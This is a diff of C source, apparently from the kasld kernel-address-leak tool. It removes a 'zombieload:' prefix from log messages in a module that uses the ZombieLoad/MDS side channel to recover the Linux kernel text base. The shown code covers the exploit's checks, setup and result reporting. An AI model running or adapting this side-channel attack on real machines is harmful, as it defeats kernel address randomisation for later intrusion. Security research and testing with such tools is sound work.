@@ -410,18 +410,18 @@ int main(void) {
 
   kasld_info("trying the zombieload MDS side-channel ...");
   if (!is_intel_cpu()) {
-    kasld_err("zombieload: not an Intel CPU; MDS is Intel-specific");
+    kasld_err("not an Intel CPU; MDS is Intel-specific");
     return kasld_disp_absent("not an Intel CPU");
   }
 
   if (!has_rtm()) {
-    kasld_err("zombieload: TSX/RTM not available (CPUID); "
+    kasld_err("TSX/RTM not available (CPUID); "
               "required for MDS fault suppression");
     return kasld_disp_absent("TSX/RTM not available");
   }
 
   if (!rtm_is_functional()) {
-    kasld_err("zombieload: TSX/RTM disabled at runtime; "
+    kasld_err("TSX/RTM disabled at runtime; "
               "CPUID reports RTM but transactions abort immediately "
               "(microcode update or hypervisor restriction)");
     return kasld_disp_absent("TSX/RTM disabled at runtime");
@@ -429,32 +429,31 @@ int main(void) {
 
   int mds_status = check_mds_status();
   if (mds_status == 2) {
-    kasld_err("zombieload: CPU not affected by MDS (hardware fix)");
+    kasld_err("CPU not affected by MDS (hardware fix)");
     return kasld_disp_mitigation("mds",
                                  "CPU not affected by MDS (hardware fix)");
   }
   if (mds_status == 1) {
-    kasld_info("zombieload: MDS mitigations active "
+    kasld_info("MDS mitigations active "
                "(VERW buffer clearing); attack may not work");
   } else if (mds_status == 0) {
-    kasld_info("zombieload: MDS mitigations not active; "
+    kasld_info("MDS mitigations not active; "
                "CPU may be vulnerable");
   }
 
   debug_mode = kasld_env_enabled("KASLD_ZOMBIELOAD_DEBUG");
 
-  kasld_info("zombieload: using TSX abort mode");
+  kasld_info("using TSX abort mode");
 
   memset(probe, 1, sizeof(probe));
 
   cache_miss_threshold = detect_flush_reload_threshold();
-  kasld_info("zombieload: cache miss threshold: %zu cycles",
-             cache_miss_threshold);
+  kasld_info("cache miss threshold: %zu cycles", cache_miss_threshold);
 
   /* Allocate faulting page (PROT_NONE — not readable) */
   fault_page = mmap(NULL, 4096, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
   if (fault_page == MAP_FAILED) {
-    kasld_err("zombieload: failed to map faulting page");
+    kasld_err("failed to map faulting page");
     return kasld_disp_inconclusive("failed to map faulting page");
   }
 
@@ -523,7 +522,7 @@ int main(void) {
   munmap(fault_page, 4096);
 
   if (total_probe_hits == 0) {
-    kasld_err("zombieload: no transient execution reached the probe "
+    kasld_err("no transient execution reached the probe "
               "array across %d runs; the faulting load inside TSX is aborting "
               "the transaction before any transient forwarding occurs "
               "(hypervisor intercept, TSX not truly entering transactional "
@@ -534,7 +533,7 @@ int main(void) {
   }
 
   if (total_probe_hits < MDS_MIN_HITS) {
-    kasld_err("zombieload: transient leak chain is not producing "
+    kasld_err("transient leak chain is not producing "
               "address-dependent cache fills (%d probe hits across %d runs, "
               "scattered across offsets; %d required per offset for signal). "
               "Transient execution appears to be happening but the leaked "
@@ -549,12 +548,12 @@ int main(void) {
 
   if (!addr) {
     if (mds_status == 1) {
-      kasld_err("zombieload: no kernel address found "
+      kasld_err("no kernel address found "
                 "(MDS mitigations likely effective)");
       kasld_disposition(DISP_INCONCLUSIVE, NULL,
                         "no kernel address (MDS mitigations likely effective)");
     } else {
-      kasld_err("zombieload: no kernel address found "
+      kasld_err("no kernel address found "
                 "(signal present but no kernel text pattern detected)");
       kasld_disposition(DISP_INCONCLUSIVE, NULL,
                         "no kernel-text pattern in the signal");
@@ -571,14 +570,14 @@ int main(void) {
    * a scatter-minimum vote produces on a dead prefetch channel). Fail closed
    * instead — an uncorroborated timing base is worse than none. */
   if (best_count * 2 <= MDS_RUNS) {
-    kasld_err("zombieload: runs do not agree on a base (best %d/%d agree); "
+    kasld_err("runs do not agree on a base (best %d/%d agree); "
               "the recovered bytes are not converging on one address, so "
               "there is no corroborated base to report",
               best_count, MDS_RUNS);
     return 0;
   }
 
-  kasld_found("zombieload: kernel text base = 0x%016lx", addr);
+  kasld_found("kernel text base = 0x%016lx", addr);
   kasld_result_sample(KASLD_TYPE_VIRT, REGION_KERNEL_TEXT, addr, NULL,
                       CONF_TIMING);
 
